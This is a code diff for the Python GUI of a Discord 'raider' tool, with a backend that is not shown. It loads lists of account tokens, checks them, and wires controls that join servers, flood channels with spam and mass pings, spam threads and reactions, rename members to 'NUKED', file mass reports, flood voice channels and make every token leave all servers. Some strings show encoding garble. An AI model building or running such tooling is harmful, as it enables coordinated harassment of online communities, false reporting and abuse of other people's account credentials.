+            self._chat_box.insert("end", f"{a}: ", "author")
+            self._chat_box.insert("end", f"{c}\n", "bot_msg" if b else "msg")
+            self._chat_box.see("end")
+            self._chat_box.configure(state="disabled")
+        self.after(0, do)
+
+    def _raid_log(self, msg, tag="n"):
+        ts  = time.strftime("%H:%M:%S")
+        sym = {"s": "+", "e": "x", "w": "!", "i": "*", "a": ">", "d": "-", "n": " "}.get(tag, " ")
+        def do():
+            self._raid_log_box.configure(state="normal")
+            self._raid_log_box.insert("end", f" {ts} ", "ts")
+            self._raid_log_box.insert("end", f" [{sym}] ", "sym")
+            self._raid_log_box.insert("end", f"{msg}\n", tag)
+            self._raid_log_box.see("end")
+            self._raid_log_box.configure(state="disabled")
+        self.after(0, do)
+
+    def _raid_clear_log(self):
+        self._raid_log_box.configure(state="normal")
+        self._raid_log_box.delete("1.0", "end")
+        self._raid_log_box.configure(state="disabled")
+
+    def _get_raid_tokens(self):
+        return [t.strip()
+                for t in self._token_box.get("1.0", "end").strip().split("\n")
+                if t.strip()]
+
+    def _get_raid_count(self):
+        try:    return int(self._raid_count.get().strip())
+        except: return 10
+
+    def _update_raid_ids_lbl(self):
+        def sh(v): return v if len(v) <= 14 else v[:12] + "…"
+        self._raid_ids_lbl.configure(
+            text=f"  srv: {sh(self._raid_guild.get() or '—')}  |  "
+                 f"ch: {sh(self._raid_channel.get() or '—')}  |  "
+                 f"msg: {sh(self._raid_msgid.get() or '—')}")
+
+    def _raid_refresh_servers(self):
+        if not self._require_valid(): return
+        self._raid_log("fetching servers…", "i")
+        self._raid_server_menu.configure(values=["loading…"], text_color=DIM)
+        self._raid_server_menu.set("loading…")
+        async def _go():
+            guilds = await self.raider.fetch_guilds()
+            def upd():
+                if not guilds:
+                    self._raid_server_menu.configure(values=["no servers"], text_color=RED)
+                    self._raid_server_menu.set("no servers")
+                    return
+                self._raid_guild_map = {n: gid for gid, n, _ in guilds}
+                names = [n for _, n, _ in guilds]
+                self._raid_server_menu.configure(values=names, text_color=FG)
+                self._raid_server_menu.set(f"{len(names)} servers")
+                self._raid_log(f"found {len(names)} servers", "s")
+            self.after(0, upd)
+        self.raider.run(_go())
+
+    def _on_raid_server_pick(self, name):
+        if name not in self._raid_guild_map: return
+        gid = str(self._raid_guild_map[name])
+        self._raid_guild.delete(0, "end")
+        self._raid_guild.insert(0, gid)
+        self._raid_server_menu.configure(text_color=GOLD)
+        self._raid_log(f"server â†’ {name} ({gid})", "i")
+        self._update_raid_ids_lbl()
+        self._raid_refresh_channels()
+
+    def _raid_refresh_channels(self):
+        gid = self._raid_guild.get().strip()
+        if not gid:
+            self._raid_log("select a server first", "w"); return
+        if not self._require_valid(): return
+        self._raid_channel_menu.configure(values=["loading…"], text_color=DIM)
+        self._raid_channel_menu.set("loading…")
+        async def _go():
+            channels = await self.raider.fetch_channels(gid)
+            def upd():
+                if not channels:
+                    self._raid_channel_menu.configure(values=["no channels"], text_color=RED)
+                    self._raid_channel_menu.set("no channels")
+                    return
+                self._raid_channel_map = {d: cid for cid, d, _ in channels}
+                names = [d for _, d, _ in channels]
+                self._raid_channel_menu.configure(values=names, text_color=FG)
+                self._raid_channel_menu.set(f"{len(names)} channels")
+                self._raid_log(f"loaded {len(names)} channels", "s")
+            self.after(0, upd)
+        self.raider.run(_go())
+
+    def _on_raid_channel_pick(self, name):
+        if name not in self._raid_channel_map: return
+        cid = str(self._raid_channel_map[name])
+        self._raid_channel.delete(0, "end")
+        self._raid_channel.insert(0, cid)
+        self._raid_channel_menu.configure(text_color=CYAN)
+        self._raid_log(f"channel â†’ {name} ({cid})", "i")
+        self._update_raid_ids_lbl()
+        self._raid_refresh_messages()
+
+    def _raid_refresh_messages(self):
+        cid = self._raid_channel.get().strip()
+        if not cid:
+            self._raid_log("select a channel first", "w"); return
+        if not self._require_valid(): return
+        self._raid_msg_menu.configure(values=["loading…"], text_color=DIM)
+        self._raid_msg_menu.set("loading…")
+        async def _go():
+            messages = await self.raider.fetch_messages(cid)
+            def upd():
+                if not messages:
+                    self._raid_msg_menu.configure(values=["no messages"], text_color=RED)
+                    self._raid_msg_menu.set("no messages")
+                    return
+                self._raid_msg_map = {d: mid for mid, d in messages}
+                names = [d for _, d in messages]
+                self._raid_msg_menu.configure(values=names, text_color=FG)
+                self._raid_msg_menu.set(f"{len(names)} messages")
+                self._raid_log(f"loaded {len(names)} messages", "s")
+            self.after(0, upd)
+        self.raider.run(_go())
+
+    def _on_raid_msg_pick(self, name):
+        if name not in self._raid_msg_map: return
+        mid = str(self._raid_msg_map[name])
+        self._raid_msgid.delete(0, "end")
+        self._raid_msgid.insert(0, mid)
+        self._raid_msg_menu.configure(text_color=PURPLE_A)
+        self._raid_log(f"message â†’ {mid}", "i")
+        self._update_raid_ids_lbl()
+
+    def _raid_check_tokens(self):
+        tokens = self._get_raid_tokens()
+        if not tokens:
+            self._raid_log("paste some tokens first", "w"); return
+        self.raider.log = self._raid_log
+        async def _go():
+            await self.raider.check_tokens(tokens)
+            def do():
+                n = len(self.raider.valid)
+                self._raider_count_lbl.configure(
+                    text=f"{n} valid", text_color=GREEN if n else RED)
+                if n: self._raid_refresh_servers()
+            self.after(0, do)
+        self.raider.run(_go())
+
+    def _raid_load_file(self):
+        from tkinter import filedialog
+        path = filedialog.askopenfilename(
+            title="Load Tokens", filetypes=[("Text", "*.txt"), ("All", "*.*")])
+        if path:
+            try:
+                with open(path) as f: data = f.read()
+                self._token_box.delete("1.0", "end")
+                self._token_box.insert("1.0", data.strip())
+                self._raid_log(
+                    f"loaded {len([l for l in data.splitlines() if l.strip()])} tokens", "s")
+            except Exception as ex:
+                self._raid_log(f"load error: {ex}", "e")
+
+    def _require_valid(self):
+        if not self.raider.valid:
+            self._raid_log("check tokens first", "w"); return False
+        return True
+
+    def _raid_join(self):
+        if not self._require_valid(): return
+        inv = self._raid_invite.get().strip()
+        if not inv: self._raid_log("enter invite link", "w"); return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.join_server(inv))
+
+    def _raid_spam(self):
+        if not self._require_valid(): return
+        cid = self._raid_channel.get().strip()
+        if not cid: self._raid_log("select a channel first", "w"); return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.spam_channel(
+            cid, self._raid_msg.get().strip() or "GET NUKED ðŸ’€", self._get_raid_count()))
+
+    def _raid_mass_ping(self):
+        if not self._require_valid(): return
+        cid = self._raid_channel.get().strip()
+        if not cid: self._raid_log("select a channel first", "w"); return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.mass_ping(cid, self._get_raid_count()))
+
+    def _raid_threads(self):
+        if not self._require_valid(): return
+        cid = self._raid_channel.get().strip()
+        if not cid: self._raid_log("select a channel first", "w"); return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.thread_spam(
+            cid, self._raid_nick.get().strip() or "RAIDED", self._get_raid_count()))
+
+    def _raid_react(self):
+        if not self._require_valid(): return
+        cid = self._raid_channel.get().strip()
+        mid = self._raid_msgid.get().strip()
+        if not cid or not mid:
+            self._raid_log("select channel and message first", "w"); return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.react_spam(cid, mid))
+
+    def _raid_nicks(self):
+        if not self._require_valid(): return
+        gid = self._raid_guild.get().strip()
+        if not gid: self._raid_log("select a server first", "w"); return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.change_nicks(gid, self._raid_nick.get().strip() or "NUKED"))
+
+    def _raid_leave(self):
+        if not self._require_valid(): return
+        gid = self._raid_guild.get().strip()
+        if not gid: self._raid_log("select a server first", "w"); return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.leave_server(gid))
+
+    def _raid_status(self):
+        if not self._require_valid(): return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.set_status(self._raid_msg.get().strip() or "nuked"))
+
+    def _raid_info(self):
+        if not self._require_valid(): return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.token_info())
+
+    def _raid_report(self):
+        if not self._require_valid(): return
+        gid = self._raid_guild.get().strip()
+        cid = self._raid_channel.get().strip()
+        mid = self._raid_msgid.get().strip()
+        if not all([gid, cid, mid]):
+            self._raid_log("select server, channel and message first", "w"); return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.mass_report(gid, cid, mid))
+
+    def _raid_vc_flood(self):
+        if not self._require_valid(): return
+        gid = self._raid_guild.get().strip()
+        if not gid: self._raid_log("select a server first", "w"); return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.vc_flood(gid))
+
+    def _raid_acc_nuke(self):
+        if not self._require_valid(): return
+        if not messagebox.askyesno("Account Nuke", "Leave ALL servers on ALL tokens?"):
+            self._raid_log("cancelled", "w"); return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.account_nuke())
+
+    def _raid_bio(self):
+        if not self._require_valid(): return
+        bio = self._raid_msg.get().strip()
+        if not bio: self._raid_log("enter bio text in Spam Message field", "w"); return
+        self.raider.log = self._raid_log
+        self.raider.run(self.raider.bio_change(bio))
+
+
+if __name__ == "__main__":
+    import customtkinter as _ctk
+    _ctk.deactivate_automatic_dpi_awareness()
+    import tkinter as _tk
+    _root = _tk.Tk()
+    _root.withdraw()
+    _root.tk.call('tk', 'scaling', 1.0)
+    _root.update_idletasks()
+    _root.destroy()
+    App().mainloop()
